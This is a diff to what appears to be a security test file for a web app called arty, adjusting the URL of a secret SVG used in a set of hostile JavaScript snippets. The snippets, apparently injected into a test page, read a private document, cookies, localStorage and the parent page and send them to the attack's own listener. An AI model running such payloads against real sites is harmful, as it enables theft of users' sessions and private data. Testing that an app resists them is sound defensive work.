@@ -19,6 +19,9 @@ from arty.app import create_app
 SECRET = "a passage only the owner may read"
 WRITTEN = "written by the page"
 
+PICTURE = f"""<svg xmlns="http://www.w3.org/2000/svg" width="7"><!-- {SECRET} --></svg>""".encode()
+SHOWN = f"/picture/shown/1/{files.digest(PICTURE)}/secret.svg"
+
 # OUT is the address of the attack's own listener, and SECURE the same with https.
 READ = {
     "a document": """fetch("/api/v1/docs/secret", {credentials: "include"})
@@ -26,11 +29,11 @@ READ = {
     "the cookies": "tell(document.cookie)",
     "the storage": "tell(parent.localStorage.getItem('note'))",
     "the page of arty": "tell(parent.document.body.innerText)",
-    "a picture": """fetch("/picture/shown/1/secret.svg", {credentials: "include"})
+    "a picture": """fetch("SHOWN", {credentials: "include"})
         .then(r => r.text()).then(tell)""",
     "the size of a picture": """const img = new Image()
         img.onload = () => tell("in the picture " + img.naturalWidth)
-        img.src = "/picture/shown/1/secret.svg\"""",
+        img.src = "SHOWN\"""",
 }
 CHANGE = {
     "comment as the owner": f"""fetch("/api/v1/docs/secret/threads", {{
@@ -181,7 +184,7 @@ parent.postMessage({ready: true}, "*")
 def hostile(attack: str, host: str, clicked: bool) -> dict[str, bytes]:
     script = HOSTILE % {
         "host": host,
-        "script": ATTACKS[attack],
+        "script": ATTACKS[attack].replace("SHOWN", SHOWN),
         "clicked": "true" if clicked else "false",
     }
     inline = f"{PAGE}<script>{script}</script>"
